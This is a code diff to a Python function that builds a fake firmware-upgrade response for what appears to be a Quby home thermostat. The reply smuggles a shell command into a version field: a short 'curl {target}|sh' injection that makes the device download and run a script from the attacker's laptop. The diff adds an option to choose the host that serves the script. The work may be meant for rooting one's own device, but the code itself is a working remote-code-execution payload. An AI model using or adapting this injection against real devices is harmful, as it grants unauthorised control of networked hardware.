@@ -137,13 +137,16 @@ def make_upgrade_response(
     laptop_ip: str,
     payload_port: int,
     dest_uuid: str | None = None,
+    *,
+    inject_host: str | None = None,
 ) -> str:
-    """Bouw GetUpgradeResponse XML met korte shell-injectie naar de lokale payload-server."""
+    """Bouw GetUpgradeResponse XML met korte shell-injectie (<= 16 tekens met poort 80) naar de lokale server."""
     dest_cn = _xml_attr(cn or "unknown")
     uuid = _xml_attr(dest_uuid or (f"{cn}:hcb_config" if cn else "unknown:hcb_config"))
     rid = _xml_attr(requestid or "1")
     port_int = int(payload_port)
-    target = laptop_ip if port_int == 80 else f"{laptop_ip}:{port_int}"
+    host = (inject_host or laptop_ip).strip()
+    target = host if port_int == 80 else f"{host}:{port_int}"
     inject = _xml_attr(f"7.;curl {target}|sh;;")
     return (
         f'<action xmlns:u="http://schema.homeautomationeurope.com/quby" class="response" '
